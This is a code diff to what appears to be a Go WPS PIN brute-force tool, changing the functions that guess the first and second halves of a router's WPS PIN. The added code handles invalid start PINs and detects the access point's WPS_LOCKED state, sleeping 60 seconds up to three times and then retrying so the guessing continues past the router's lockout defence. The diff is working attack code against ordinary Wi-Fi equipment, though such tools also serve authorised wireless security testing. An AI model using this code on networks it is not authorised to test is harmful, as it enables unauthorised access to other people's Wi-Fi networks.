@@ -84,6 +84,13 @@ func (c *Companion) SmartBruteforce(bssid, startPin string, delay float64) {
 		}
 	} else if len(startPin) > 7 {
 		mask = startPin[:7]
+	} else if len(startPin) == 5 || len(startPin) == 6 {
+		// 5–6 digits is not a valid mask (first-half=4, second-half=7).
+		// Warn and fall back to a fresh sweep so SaveSession does not
+		// silently record a meaningless mask.
+		ui.Warnf("Start PIN must be 4 or 7 digits; got %d — starting fresh (mask 0000)", len(startPin))
+		mask = "0000"
+		fresh = true
 	} else {
 		mask = startPin
 	}
@@ -137,6 +144,18 @@ func (c *Companion) firstHalfBruteforce(bssid, fHalf string, delay float64) (str
 		if c.status.IsFirstHalfValid() {
 			ui.Successf("First half found")
 			return fHalf, true
+		} else if c.status.Status == "WPS_LOCKED" {
+			c.lockouts++
+			if c.lockouts > 3 {
+				ui.Failf("AP remains locked after 3 waits — aborting")
+				return "", false
+			}
+			ui.Warnf("AP locked (wait %d/3) — sleeping 60s…", c.lockouts)
+			if !c.sleepInterruptible(60 * time.Second) {
+				return "", false
+			}
+			c.status.Status = ""
+			continue // retry the same half, do not advance
 		} else if c.status.Status == "WPS_FAIL" {
 			fails++
 			if fails > maxWpsFailRetries {
@@ -147,6 +166,7 @@ func (c *Companion) firstHalfBruteforce(bssid, fHalf string, delay float64) (str
 			continue // retry the same half, do not advance
 		}
 		fails = 0
+		c.lockouts = 0
 		fHalf = fmt.Sprintf("%04d", fv+1)
 		c.bruteforce.registerAttempt(fHalf)
 		if delay > 0 {
@@ -172,6 +192,18 @@ func (c *Companion) secondHalfBruteforce(bssid, fHalf, sHalf string, delay float
 		c.SingleConnection(bssid, pin, false, false, false, false, false)
 		if c.status.LastMMsg > 6 {
 			return pin, true
+		} else if c.status.Status == "WPS_LOCKED" {
+			c.lockouts++
+			if c.lockouts > 3 {
+				ui.Failf("AP remains locked after 3 waits — aborting")
+				return "", false
+			}
+			ui.Warnf("AP locked (wait %d/3) — sleeping 60s…", c.lockouts)
+			if !c.sleepInterruptible(60 * time.Second) {
+				return "", false
+			}
+			c.status.Status = ""
+			continue // retry the same half, do not advance
 		} else if c.status.Status == "WPS_FAIL" {
 			fails++
 			if fails > maxWpsFailRetries {
@@ -182,6 +214,7 @@ func (c *Companion) secondHalfBruteforce(bssid, fHalf, sHalf string, delay float
 			continue // retry the same half, do not advance
 		}
 		fails = 0
+		c.lockouts = 0
 		sHalf = fmt.Sprintf("%03d", sv+1)
 		c.bruteforce.registerAttempt(fHalf + sHalf)
 		if delay > 0 {
